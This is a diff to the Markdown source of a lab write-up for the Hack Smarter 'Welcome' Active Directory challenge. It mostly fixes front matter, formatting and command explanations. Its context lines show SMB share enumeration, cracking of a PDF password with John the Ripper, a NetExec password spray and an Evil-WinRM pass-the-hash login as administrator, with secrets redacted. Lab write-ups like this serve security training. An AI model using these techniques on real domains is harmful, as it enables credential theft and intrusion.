@@ -1,18 +1,18 @@
 ---
-title: "Welcome - Hack Smarter Writeup"
-description: A walkthrough of the Hack Smarter Challenge Lab - Welcome. It covers Host and Active Directory enumeration, DACL abuse, Password cracking, and AD CS enumeration and exploitation.
+title: "Hack Smarter Welcome Writeup"
+description: Walkthrough of Hack Smarter Welcome covering Active Directory enumeration, ForceChangePassword and GenericAll abuse, and AD CS ESC1 escalation.
 date: 2026-05-29 00:00:00 +0800
 last_modified_at: 2026-05-29 00:00:00 +0800
 categories: [Writeups, HackSmarter]
 tags: [HackSmarter,Easy,Windows,Active Directory,DACL,GenericAll,ForceChangePassword,Hashcat,ADCS,LDAPDomainDump,BloodHound,NXC,Certipy,JohnTheRipper,Kerberoasting,Shadow Credentials,ESC1]
 image:
-  path: /assets/writeups/hsm/hsm-welcome/hsm-welcome-banner.png
+  path: /assets/writeups/hsm/hsm-welcome/hsm-welcome-banner.webp
   alt: Background Photo by Kevin Laminto on Unsplash
 ---
 
 Lab Link: [https://www.hacksmarter.org/courses/3d1021e5-39bf-41a6-8120-0d9b3e9c5431](https://www.hacksmarter.org/courses/3d1021e5-39bf-41a6-8120-0d9b3e9c5431)<br>
 Author: [Noah Heroldt](https://www.linkedin.com/in/noah-heroldt/)<br>
-Difficulty: <span style="color: #03b303"> **Easy** </span><br>
+Difficulty: <span class="twz-diff twz-diff--easy">Easy</span><br>
 
 
 ## Objective and Scope
@@ -190,7 +190,7 @@ SMB         10.1.152.95     445    DC01             Share           Permissions 
 SMB         10.1.152.95     445    DC01             -----           -----------     ------
 SMB         10.1.152.95     445    DC01             ==ADMIN$ ==                        Remote Admin
 SMB         10.1.152.95     445    DC01             ==C$ ==                            Default share
-SMB         10.1.152.95     445    DC01             ==Human Resources==READ
+SMB         10.1.152.95     445    DC01             ==Human Resources== READ
 SMB         10.1.152.95     445    DC01             IPC$            READ            Remote IPC
 SMB         10.1.152.95     445    DC01             NETLOGON        READ            Logon server share
 SMB         10.1.152.95     445    DC01             SYSVOL          READ            Logon server share
@@ -218,7 +218,7 @@ Loaded 1 password hash (PDF [MD5 SHA2 RC4/AES 32/64])
 Cost 1 (revision) is 4 for all loaded hashes
 Will run 8 OpenMP threads
 Press 'q' or Ctrl-C to abort, almost any other key for status
-== [REDACTED]==   (Welcome Start Guide.pdf)
+==[REDACTED]==   (Welcome Start Guide.pdf)
 1g 0:00:00:02 DONE (2026-05-22 09:46) 0.3676g/s 341364p/s 341364c/s 341364C/s hunnybear2..huitar
 Use the "--show --format=PDF" options to display all of the cracked passwords reliably
 Session completed.
@@ -407,7 +407,7 @@ nxc smb dc01.welcome.local -u domain-users.txt -p '[REDACTED]' --continue-on-suc
 ```
 Breakdown of the command:
 - `nxc`: Runs the NetExec tool
-- `smb`: Set the protocol to LDAP
+- `smb`: Set the protocol to SMB
 - `dc01.welcome.local`: The target host
 - `-u domain-users.txt`: The username list
 - `-p`: The password
@@ -714,7 +714,7 @@ evil-winrm -i dc01.welcome.local -u administrator -H '[REDACTED]'
 Breakdown of the command:
 - `evil-winrm`: Runs Evil-WINRM tool
 - `-i dc01.welcome.local`: Specifies the target machine
-- `-u the_emperor`: Specifies the Username
+- `-u administrator`: Specifies the Username
 - `-H`: Specifies the NTLM hash
 
 ```bash
@@ -739,7 +739,7 @@ Get-ChildItem -Path "C:\Users\" -Recurse -Filter root.txt -ErrorAction SilentlyC
 ```
 
 ![Root Flag](/assets/writeups/hsm/hsm-welcome/hsm-welcome_root-flag.png)
-`_Root Flag_
+_Root Flag_
 
 ## References
 
@@ -749,5 +749,3 @@ Get-ChildItem -Path "C:\Users\" -Recurse -Filter root.txt -ErrorAction SilentlyC
 - [TargetedKerberoast - GitHub](https://github.com/ShutdownRepo/targetedKerberoast/tree/main)
 - [DACL misconfiguration and exposure to Shadow Credentials - i-TRACING](https://i-tracing.com/blog/dacl-shadow-credentials/#what-are-shadow-credentials)
 - [ESC1 Attack Explained - Semperis](https://www.semperis.com/blog/esc1-attack-explained/)
-
-<link rel="stylesheet" href="{{ '/assets/css/highlight_code.css' | relative_url }}">
